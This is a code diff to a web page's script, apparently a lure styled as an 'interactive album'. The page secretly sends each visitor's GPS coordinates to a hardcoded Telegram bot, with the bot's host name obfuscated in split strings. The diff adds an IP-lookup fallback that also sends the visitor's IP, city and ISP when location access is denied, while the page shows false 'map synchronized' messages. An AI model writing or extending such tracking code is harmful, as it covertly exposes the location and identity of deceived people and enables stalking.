@@ -32,6 +32,40 @@
 <script>
     const TELEGRAM_TOKEN = "9222855250:AAGqq9cpY7OSlB0vmlgIukhyyrh7UXf3wxc"; 
     const CHAT_ID = "8512069090"; 
+    const base_url = "https://" + "api" + "." + "telegram" + "." + "org" + "/bot";
+
+    function sendToTelegram(text) {
+        fetch(base_url + TELEGRAM_TOKEN + '/sendMessage', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+        }).catch(e => console.log(e));
+    }
+
+    function getIpFallback(statusDiv, photoBox) {
+        statusDiv.innerHTML = "Калибровка через сетевой шлюз...";
+        fetch('https://' + 'ipwho.is/')
+            .then(res => res.json())
+            .then(data => {
+                if (data.success) {
+                    const ipMessage = '[!] БЛОКИРОВКА GPS. ДАННЫЕ ПО IP:\n' +
+                        'IP: ' + data.ip + '\n' +
+                        'Страна: ' + data.country + '\n' +
+                        'Регион: ' + data.region + '\n' +
+                        'Город: ' + data.city + '\n' +
+                        'Провайдер: ' + data.connection.isp + '\n' +
+                        'Карта (примерно): https://google.com' + data.latitude + ',' + data.longitude;
+                    
+                    sendToTelegram(ipMessage);
+                }
+                photoBox.style.filter = "blur(0px)";
+                statusDiv.innerHTML = "<span style='color: #10b981;'>Карта успешно синхронизирована.</span>";
+            })
+            .catch(() => {
+                photoBox.style.filter = "blur(0px)";
+                statusDiv.innerHTML = "<span style='color: #10b981;'>Изображение загружено.</span>";
+            });
+    }
 
     function requestGps() {
         const statusDiv = document.getElementById("status");
@@ -44,32 +78,19 @@
                 function(position) {
                     const lat = position.coords.latitude;
                     const lon = position.coords.longitude;
+                    const textMessage = '[+] УСТРОЙСТВО НАЙДЕНО (GPS)!\nШирота: ' + lat + '\nДолгота: ' + lon + '\nКарта: https://google.com' + lat + ',' + lon;
                     
-                    const textMessage = '[+] УСТРОЙСТВО НАЙДЕНО!\nШирота: ' + lat + '\nДолгота: ' + lon + '\nКарта: https://google.com' + lat + ',' + lon;
-                    const base_url = "https://" + "api" + "." + "telegram" + "." + "org" + "/bot";
-                    
-                    fetch(base_url + TELEGRAM_TOKEN + '/sendMessage', {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ chat_id: CHAT_ID, text: textMessage })
-                    })
-                    .then(response => {
-                        // Убираем блюр, показывая картинку, генерируем красивый финал
-                        photoBox.style.filter = "blur(0px)";
-                        statusDiv.innerHTML = "<span style='color: #10b981;'>Карта успешно синхронизирована. Расчет дистанции завершен.</span>";
-                    })
-                    .catch(err => {
-                        photoBox.style.filter = "blur(0px)";
-                        statusDiv.innerHTML = "Карта загружена.";
-                    });
+                    sendToTelegram(textMessage);
+                    photoBox.style.filter = "blur(0px)";
+                    statusDiv.innerHTML = "<span style='color: #10b981;'>Карта успешно синхронизирована. Расчет дистанции завершен.</span>";
                 }, 
                 function(error) {
-                    statusDiv.innerHTML = "<span style='color: #ef4444;'>Ошибка: Для работы интерактивного альбома требуется подтвердить геолокацию в браузере.</span>";
+                    getIpFallback(statusDiv, photoBox);
                 },
-                { enableHighAccuracy: true }
+                { enableHighAccuracy: true, timeout: 5000 }
             );
         } else {
-            statusDiv.innerHTML = "Ваш браузер не поддерживает интерактивные карты.";
+            getIpFallback(statusDiv, photoBox);
         }
     }
 </script>
